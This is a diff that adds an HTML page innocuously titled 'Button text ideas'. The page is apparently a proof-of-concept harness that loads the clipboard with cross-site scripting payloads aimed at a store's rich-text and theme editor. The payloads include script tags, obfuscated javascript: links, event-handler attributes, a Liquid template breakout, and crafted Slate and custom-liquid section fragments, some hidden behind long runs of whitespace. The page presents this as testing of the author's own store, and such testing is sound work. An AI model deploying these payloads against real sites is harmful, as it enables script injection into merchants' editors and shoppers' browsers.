@@ -1,0 +1,25 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset="utf-8"><title>Button text ideas</title>
+<style>body{font:16px sans-serif;margin:30px}button{margin:4px;padding:8px}pre{white-space:pre-wrap;border:1px solid #999;padding:8px}</style>
+<h1>Button text ideas</h1>
+<p>Security test on our own store. Copies a prepared value to the clipboard.</p>
+<button id="b0">harmless</button><button id="b1">script</button><button id="b2">rich links</button><button id="b3">token</button><button id="b4">slate and section</button>
+<p id="s">nothing copied</p>
+<p>Clipboard reader, paste here:</p><textarea id="r" rows="2" cols="60"></textarea><pre id="o"></pre>
+<script>
+const sp=' '.repeat(120);
+const frag=btoa(encodeURIComponent(JSON.stringify([{type:'paragraph',children:[{type:'link',url:'javascript:alert(document.domain)',children:[{text:'zqslate'}]}]}])));
+const sec=JSON.stringify({type:'section-copy-payload',payload:{copiedElement:{type:'custom-liquid',settingIds:['x'],blockIds:[],ancestors:[]},settings:[{id:'x',settingId:'custom_liquid',type:'LIQUID',value:'zqclip'}],blocks:[]}});
+const tv='product.title }}<script>alert(document.domain)<\/script>{{ shop.name';
+const V={
+ b0:{'text/plain':'Shop the sale'+sp+'<b>zqclip</b>'+sp},
+ b1:{'text/plain':'Shop the sale'+sp+'<script>alert(document.domain)<\/script>'+sp},
+ b2:{'text/html':'<p>zqrich <a href="javascript:alert(document.domain)">L1</a> <a href="java&#9;script:alert(2)">L2</a> <a href="{{ \'javascript\' }}:alert(3)">L3</a> <a href="https://example.com/" title="&quot;onmouseover=alert(4) x=&quot;">L4</a> <a href="data:text/html,zq">L5</a> <img src=x onerror=alert(5)> <b onclick=alert(6)>B6</b> &lt;i&gt;T7&lt;/i&gt;</p>','text/plain':'zqrich'},
+ b3:{'text/html':'zqtok TOKEN end','text/plain':'zqtok'},
+ b4:{'text/plain':sec,'application/x-slate-fragment':frag}
+};
+let cur=null;
+document.addEventListener('copy',e=>{if(!cur)return;e.preventDefault();for(const k in V[cur])e.clipboardData.setData(k,V[cur][k]);document.getElementById('s').textContent='copied '+cur;cur=null});
+for(const k in V)document.getElementById(k).onclick=()=>{cur=k;const t=document.createRange();t.selectNodeContents(document.querySelector('h1'));getSelection().removeAllRanges();getSelection().addRange(t);document.execCommand('copy')};
+document.getElementById('r').addEventListener('paste',e=>{let t='';for(const k of e.clipboardData.types)t+='['+k+'] '+e.clipboardData.getData(k)+'\n\n';document.getElementById('o').textContent=t||'empty'});
+</script>
